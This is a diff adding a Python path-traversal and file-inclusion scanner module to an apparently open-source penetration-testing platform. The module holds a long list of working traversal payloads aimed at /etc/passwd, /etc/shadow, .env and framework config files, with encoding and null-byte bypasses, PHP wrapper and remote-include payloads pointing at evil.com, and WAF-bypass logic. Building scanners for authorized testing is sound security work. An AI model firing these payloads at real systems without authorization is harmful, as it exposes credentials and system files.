@@ -1,0 +1,444 @@
+# -*- coding: utf-8 -*-
+# SPDX-License-Identifier: AGPL-3.0-or-later
+# Copyright (c) 2026 VULNCLAW Authors (see README & LICENSE)
+# This file is part of VULNCLAW / pentest_platform.
+# Licensed under GNU Affero General Public License v3.0 or later.
+
+# engines/web_file_engines.py
+"""web_file_engines —— 由 web_engines.py（web_engines）按漏洞家族拆分而来（2026-09-30）。
+
+原模块保留为 re-export 兼容壳；fixture 的 `module:` 字段已同步指向本模块。
+"""
+
+import re
+import asyncio
+from vulnclaw.core.logger import logger
+from vulnclaw.core.settings import settings
+from vulnclaw.core.utils import (
+    build_attack_url, async_get,
+)
+from vulnclaw.engines.base import BaseEngine
+from typing import Dict, List, Optional, Tuple
+
+
+from .web_engines_shared import (
+    _WAF_BLOCK_BAIL,
+)
+
+# ============================================================
+# LFIEngine
+# ============================================================
+class LFIEngine(BaseEngine):
+    """文件包含/路径遍历检测引擎"""
+    name = "lfi"
+    description = "文件包含/路径遍历检测引擎"
+
+    priority_params = [
+        "file", "page", "path", "dir", "view", "include",
+        "template", "load", "read", "cat", "doc", "document",
+        "folder", "root", "base", "config", "conf"
+    ]
+
+    _base_payloads = [
+        ("../../../../etc/passwd", "Linux passwd"),
+        ("../../../../etc/hosts", "Linux hosts"),
+        ("../../../../etc/shadow", "Linux shadow"),
+        ("../../../../etc/group", "Linux group"),
+        ("../../../../etc/fstab", "Linux fstab"),
+        ("../../../../etc/crontab", "Linux crontab"),
+        ("../../../../etc/hostname", "Linux hostname"),
+        ("../../../../etc/issue", "Linux issue"),
+        ("../../../../proc/self/environ", "Linux environ"),
+        ("../../../../proc/self/cmdline", "Linux cmdline"),
+        ("../../../../proc/version", "Linux version"),
+        ("../../../../var/log/apache/access.log", "Apache日志"),
+        ("../../../../var/log/nginx/access.log", "Nginx日志"),
+        ("../../../../var/log/auth.log", "认证日志"),
+        ("../../../../var/log/syslog", "系统日志"),
+        ("../../../../var/log/messages", "系统消息日志"),
+        ("../../../../var/log/mysql/error.log", "MySQL错误日志"),
+        ("..\\..\\..\\windows\\win.ini", "Windows win.ini"),
+        ("..\\..\\..\\windows\\system32\\drivers\\etc\\hosts", "Windows hosts"),
+        ("..\\..\\..\\boot.ini", "Windows boot.ini"),
+        ("..\\..\\..\\windows\\system.ini", "Windows system.ini"),
+        ("..\\..\\..\\windows\\php.ini", "Windows php.ini"),
+        ("..\\..\\..\\windows\\my.ini", "Windows my.ini"),
+        ("../../../../.env", ".env环境变量"),
+        ("../../../../.env.local", ".env.local"),
+        ("../../../../.env.production", ".env.production"),
+        ("../../../../.env.development", ".env.development"),
+        ("../../../../wp-config.php", "WordPress配置"),
+        ("../../../../app/config/parameters.yml", "Symfony配置"),
+        ("../../../../application/config/config.php", "CodeIgniter配置"),
+        ("../../../../config/database.php", "数据库配置"),
+        ("../../../../config/config.php", "通用配置"),
+        ("../../../../includes/config.php", "包含配置"),
+        ("../../../../settings.php", "Drupal配置"),
+        ("../../../../sites/default/settings.php", "Drupal配置"),
+        ("../../../../web.config", "web.config"),
+        ("../../../../.htaccess", ".htaccess"),
+        ("../../../../.htpasswd", ".htpasswd"),
+        ("../../../../composer.json", "Composer配置"),
+        ("../../../../package.json", "package.json"),
+        ("../../../../.git/config", "Git配置"),
+        ("../../../../.git/HEAD", "Git HEAD"),
+        ("../../../../.svn/entries", "SVN"),
+        ("....//....//....//etc/passwd", "双写路径"),
+        ("..%2f..%2f..%2f..%2fetc/passwd", "URL编码"),
+        ("..%5c..%5c..%5c..%5cwindows%5cwin.ini", "URL编码Windows"),
+        ("%2e%2e%2f%2e%2e%2f%2e%2e%2fetc/passwd", "双重编码"),
+        ("%252e%252e%252f%252e%252e%252fetc/passwd", "三重编码"),
+        ("..%252f..%252f..%252fetc/passwd", "嵌套编码"),
+        ("..%c0%af..%c0%af..%c0%afetc/passwd", "UTF-8绕过"),
+        ("../../../../etc/passwd%00", "空字节绕过"),
+        ("../../../../etc/passwd%00.jpg", "空字节+扩展名"),
+        ("../../../../etc/passwd.", "尾部点"),
+        ("../../../../etc/passwd/", "尾部斜杠"),
+        ("../../../../etc/passwd?test=1", "查询参数"),
+        ("../../../../etc/passwd#test", "锚点"),
+        ("php://filter/convert.base64-encode/resource=../../../../etc/passwd", "PHP Filter(encode)"),
+        ("php://filter/read=convert.base64-encode/resource=../../../../etc/passwd", "PHP Filter(read)"),
+        ("php://input", "PHP Input"),
+        ("expect://id", "PHP Expect"),
+        ("data://text/plain;base64,PD9waHAgc3lzdGVtKCdpZCcpOz8%2B", "PHP Data"),
+        ("http://127.0.0.1/evil.txt", "RFI-本地"),
+        ("https://evil.com/shell.txt", "RFI-远程"),
+        ("//evil.com/evil.txt", "RFI-协议相对"),
+        ("../../../../proc/self/status", "进程状态"),
+        ("../../../../proc/self/fd/", "文件描述符"),
+    ]
+
+    FILE_INCLUDE_INDICATORS = [
+        'root:x:0:0:', 'daemon:x:1:1:', 'bin:x:2:2:',
+        'sys:x:3:3:', 'nobody:x:65534:', 'www-data:x:',
+        'mysql:x:', 'postgres:x:', '[boot loader]',
+        '[operating systems]', '[extensions]', '<?php',
+        '<?xml', 'DB_PASSWORD', 'DB_USER', 'APP_KEY',
+        'SECRET_KEY', 'DATABASE_URL', 'REDIS_URL',
+        'JWT_SECRET', 'API_KEY', '# Apache', '# nginx',
+        'HKEY_LOCAL_MACHINE', 'Windows Registry',
+        '[Unit]', '[Service]', '[Install]', '127.0.0.1',
+        'localhost', '::1', '# /etc/', '#!/bin/',
+    ]
+
+    # 准确率修复：
+    # 1. 去掉 r'<pre>'（过于泛化，任何含代码示例的页面都会命中，httpbin 主页即误报）；
+    # 2. 去掉未转义的 [DIR]/[TXT]/[SND]（正则字符类，匹配任何含字母 D/T/S 的页面）。
+    DIRECTORY_LISTING_PATTERNS = [
+        r'Index of /', r'Parent Directory',
+        r'<title>Index of', r'\[DIR\]', r'\[TXT\]', r'\[SND\]',
+        r'Directory Listing', r'<a href="[^"]+/">',
+    ]
+
+    def __init__(self):
+        super().__init__()
+        import platform
+        self._is_windows = platform.system() == "Windows"
+        self._payloads_ordered = False
+        self._ordered_payloads = None
+
+    def get_payloads(self, param: str = None, max_count: int = None) -> List[Tuple[str, str]]:
+        if not self._payloads_ordered:
+            if self._is_windows:
+                windows_payloads = []
+                linux_payloads = []
+                for p, d in self._base_payloads:
+                    if 'win.ini' in p or 'boot.ini' in p or 'windows' in p.lower() or '\\' in p:
+                        windows_payloads.append((p, d))
+                    else:
+                        linux_payloads.append((p, d))
+                self._ordered_payloads = windows_payloads + linux_payloads
+            else:
+                self._ordered_payloads = self._base_payloads.copy()
+            self._payloads_ordered = True
+
+        payloads = self._ordered_payloads
+
+        if max_count is None:
+            max_count = self.max_payloads
+
+        cache_key = f"{param or 'default'}_{max_count}"
+        if cache_key in self._payload_cache:
+            return self._payload_cache[cache_key]
+
+        if param and param.lower() in self.priority_params:
+            result = payloads[:max_count]
+        else:
+            half = max(3, len(payloads) // 2)
+            result = payloads[:min(half, max_count)]
+            if param and self.priority_params:
+                for p, desc in payloads:
+                    if any(kw in desc.lower() for kw in self.priority_params):
+                        if (p, desc) not in result:
+                            result.append((p, desc))
+
+        if len(self._payload_cache) >= self._cache_max_size:
+            oldest_key = next(iter(self._payload_cache))
+            del self._payload_cache[oldest_key]
+        self._payload_cache[cache_key] = result
+        return result
+
+    async def check(
+        self,
+        url: str,
+        param: str,
+        normal_resp: Tuple[int, str, Dict],
+        parsed_query: str,
+        session,
+        **kwargs
+    ) -> Optional[Dict]:
+        if normal_resp is None or not isinstance(normal_resp, tuple) or len(normal_resp) < 2:
+            try:
+                resp = await async_get(url, session=session, timeout=5, no_retry=True)
+                if isinstance(resp, tuple) and len(resp) >= 2:
+                    normal_resp = (resp[0], resp[1] if resp[1] else "", resp[2] if len(resp) > 2 else {})
+                else:
+                    return None
+            except Exception:  # noqa: BLE001
+                return None
+
+        if isinstance(normal_resp, tuple):
+            _normal_status, normal_text = normal_resp[0], normal_resp[1]
+        else:
+            _normal_status, normal_text = normal_resp.status, await normal_resp.text()
+
+        compliant = kwargs.get('compliant', False)
+        is_static = kwargs.get('is_static', False)
+
+        if not await self._is_file_param(url, param, parsed_query, session):
+            self.log_debug(f"参数 {param} 不像文件参数，跳过 LFI 检测")
+            return None
+
+        payloads = self.get_payloads(param, max_count=kwargs.get('max_payloads', self.max_payloads))
+        if is_static:
+            payloads = payloads[:8]
+
+        for payload, desc in payloads:
+            if compliant:
+                await asyncio.sleep(0.3)
+
+            attack_url = build_attack_url(url, param, payload, parsed_query)
+
+            try:
+                attack_resp = await async_get(attack_url, session=session, timeout=settings.timeout, no_retry=True)
+
+                if isinstance(attack_resp, tuple):
+                    attack_status, attack_text = attack_resp[0], attack_resp[1]
+                else:
+                    attack_status, attack_text = attack_resp.status, await attack_resp.text()
+
+                # 准确率修复：服务器错误/限流/连接失败与 payload 无关，跳过
+                if attack_status in (0, 429) or attack_status >= 500:
+                    self.log_debug(f"攻击响应不稳定 (状态码 {attack_status})，跳过 payload: {payload[:30]}")
+                    continue
+
+                if attack_status in (403, 406) and len(attack_text) < 100:
+                    self.log_debug(f"检测到 WAF 阻断 (状态码 {attack_status})，尝试绕过...")
+                    bypass_result = await self.try_waf_bypass(
+                        url, param, payload, parsed_query, session,
+                        "unknown", normal_resp
+                    )
+                    if bypass_result:
+                        return bypass_result
+                    # P1-15b：绕过未成功且已被拦 ≥2 次 → 停止该参数后续检测
+                    if self._note_waf_block(url, param) >= _WAF_BLOCK_BAIL:
+                        self.log_debug("WAF 持续阻断且绕过未成功，停止该参数后续检测")
+                        break
+                    continue
+
+                waf_type = await self.detect_waf(attack_text)
+                if waf_type:
+                    self.log_debug(f"检测到 WAF ({waf_type})，尝试绕过...")
+                    bypass_result = await self.try_waf_bypass(
+                        url, param, payload, parsed_query, session,
+                        waf_type, normal_resp
+                    )
+                    if bypass_result:
+                        return bypass_result
+                    if self._note_waf_block(url, param) >= _WAF_BLOCK_BAIL:
+                        self.log_debug(f"WAF ({waf_type}) 持续阻断且绕过未成功，停止后续检测")
+                        break
+                    continue
+
+                if self._is_file_included(attack_text):
+                    evidence = self._extract_file_evidence(attack_text, payload)
+                    verified = self._is_strong_system_evidence(attack_text)
+                    return {
+                        'url': url,
+                        'parameter': param,
+                        'payload': payload,
+                        'type': f'文件包含-LFI({desc})',
+                        'severity': 'Critical' if verified else 'High',
+                        'ai_verdict': '极高' if verified else '高',
+                        'confidence': 'high',
+                        'evidence': evidence,
+                        'diff_ratio': 0.5,
+                        'file_read': True,
+                        'lfi_verified': verified,
+                    }
+
+                if self._is_error_disclosure(attack_text):
+                    return {
+                        'url': url,
+                        'parameter': param,
+                        'payload': payload,
+                        'type': f'路径遍历-报错泄露({desc})',
+                        'severity': 'Medium',
+                        'ai_verdict': '中',
+                        'confidence': 'medium',
+                        'evidence': f"检测到错误信息泄露（非文件内容回显）: {attack_text[:120]}",
+                        'diff_ratio': 0.5,
+                    }
+
+                if self._is_base64_content(attack_text):
+                    return {
+                        'url': url,
+                        'parameter': param,
+                        'payload': payload,
+                        'type': f'文件包含-LFI(Base64编码)({desc})',
+                        'severity': 'High',
+                        'ai_verdict': '高',
+                        'confidence': 'high',
+                        'evidence': f"检测到 Base64 编码内容: {attack_text[:100]}...",
+                        'diff_ratio': 0.5,
+                        'file_read': True,
+                        'base64_encoded': True
+                    }
+
+                # 准确率修复：目录列表特征必须是"注入后新出现"的，
+                # 正常响应中已存在（如首页自带 <pre>/链接列表）则不算
+                if self._has_directory_listing(attack_text) and not self._has_directory_listing(normal_text):
+                    return {
+                        'url': url,
+                        'parameter': param,
+                        'payload': payload,
+                        'type': '路径遍历-目录列表',
+                        'severity': 'High',
+                        'ai_verdict': '高',
+                        'confidence': 'high',
+                        'evidence': self._extract_dir_listing(attack_text),
+                        'diff_ratio': 0.5,
+                        'dir_listing': True
+                    }
+
+                has_diff, diff_ratio = self.has_response_diff(
+                    normal_resp,
+                    (attack_status, self.strip_payload_reflection(attack_text, payload), {}),
+                    threshold=0.3
+                )
+                if has_diff and len(attack_text) > len(normal_text) * 1.2:
+                    return {
+                        'url': url,
+                        'parameter': param,
+                        'payload': payload,
+                        'type': f'文件包含-疑似({desc})',
+                        'severity': 'Medium',
+                        'ai_verdict': '中',
+                        'confidence': 'medium',
+                        'evidence': f"响应长度异常变化 {diff_ratio:.1%}",
+                        'diff_ratio': diff_ratio,
+                        'suspected': True
+                    }
+
+            except Exception as e:  # noqa: BLE001
+                self.log_debug(f"LFI 检测异常 {param}: {e}")
+
+        return None
+
+    async def _is_file_param(
+        self,
+        url: str,
+        param: str,
+        parsed_query: str,
+        session
+    ) -> bool:
+        file_indicators = ['file', 'path', 'page', 'view', 'include', 'template', 'load', 'read', 'cat', 'dir', 'doc']
+        if any(ind in param.lower() for ind in file_indicators):
+            return True
+
+        try:
+            test_payload = "test.txt"
+            test_url = build_attack_url(url, param, test_payload, parsed_query)
+            resp = await async_get(test_url, session=session, timeout=5, no_retry=True)
+
+            if isinstance(resp, tuple):
+                text = resp[1]
+                status = resp[0]
+            else:
+                text = await resp.text()
+                status = resp.status
+
+            if status in (404, 403) or "not found" in text.lower():
+                return True
+        except Exception:  # noqa: BLE001
+            logger.debug("suppressed exception (engine audit)")
+
+        return True
+
+    def _is_file_included(self, text: str) -> bool:
+        for indicator in self.FILE_INCLUDE_INDICATORS:
+            if indicator in text:
+                return True
+        return False
+
+    def _is_strong_system_evidence(self, text: str) -> bool:
+        """A6 读取证明：响应含强系统文件特征（只有真实读到系统文件才会出现），
+        才认定实锤（lfi_verified），避免把普通字符串回显误判为高危。
+        """
+        STRONG = [
+            'root:x:0:0:', 'daemon:x:1:1:', 'bin:x:2:2:', 'nobody:x:65534:',
+            'mysql:x:', 'postgres:x:', '[boot loader]', '[operating systems]',
+            '[extensions]', 'HKEY_LOCAL_MACHINE', '[Unit]', '[Service]', '[Install]',
+        ]
+        return any(s in text for s in STRONG)
+
+    def _is_error_disclosure(self, text: str) -> bool:
+        """A6 报错泄露降级：响应是框架/语言错误信息（而非文件内容）时，
+        只能证明路径遍历存在，不能证明读到文件内容，降级 Medium。
+        """
+        ERROR_PATTERNS = [
+            'failed to open stream', 'no such file or directory',
+            'open_basedir', 'warning:', 'fatal error:', 'traceback',
+            'filenotfounderror', 'permission denied', 'include(',
+            'java.io.filenotfoundexception', 'system.io.filenotfoundexception',
+        ]
+        low = text.lower()
+        return any(p in low for p in ERROR_PATTERNS)
+
+    def _is_base64_content(self, text: str) -> bool:
+        base64_pattern = r'^[A-Za-z0-9+/=]+$'
+        lines = text.split('\n')
+        base64_lines = 0
+        for line in lines:
+            line = line.strip()
+            if len(line) > 20 and re.match(base64_pattern, line):
+                base64_lines += 1
+                if base64_lines > 3:
+                    return True
+        return False
+
+    def _has_directory_listing(self, text: str) -> bool:
+        for pattern in self.DIRECTORY_LISTING_PATTERNS:
+            if re.search(pattern, text, re.I):
+                return True
+        return False
+
+    def _extract_file_evidence(self, text: str, payload: str) -> str:
+        for indicator in self.FILE_INCLUDE_INDICATORS:
+            if indicator in text:
+                lines = text.split('\n')
+                for line in lines:
+                    if indicator in line:
+                        return line[:200]
+        return text[:200]
+
+    def _extract_dir_listing(self, text: str) -> str:
+        links = re.findall(r'<a href="([^"]+)"', text)
+        if links:
+            return f"发现 {len(links)} 个目录项: {', '.join(links[:10])}"
+        files = re.findall(r'([a-zA-Z0-9._-]+)\s+\d{4}-\d{2}-\d{2}', text)
+        if files:
+            return f"发现 {len(files)} 个文件: {', '.join(files[:10])}"
+        return "目录列表已开启"
+
+
